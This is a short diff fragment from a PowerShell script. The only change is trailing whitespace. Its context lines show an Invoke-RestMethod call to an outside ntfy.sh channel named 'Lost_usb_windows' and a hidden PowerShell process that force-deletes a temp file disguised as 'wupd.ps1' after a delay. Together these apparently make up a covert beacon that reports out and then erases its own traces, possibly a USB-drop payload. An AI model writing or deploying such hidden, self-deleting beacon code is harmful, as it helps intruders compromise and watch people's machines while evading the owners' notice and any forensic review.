@@ -19,4 +19,4 @@ Invoke-RestMethod "https://ntfy.sh/Lost_usb_windows" `
 
 # self-cleanup: delete the temp copy after a delay
 Start-Process powershell -WindowStyle Hidden -ArgumentList `
-  '-NoProfile','-Command',"sleep 20; Remove-Item `'$env:TEMP\wupd.ps1`' -Force -ErrorAction SilentlyContinue"
+  '-NoProfile','-Command',"sleep 20; Remove-Item `'$env:TEMP\wupd.ps1`' -Force -ErrorAction SilentlyContinue" 
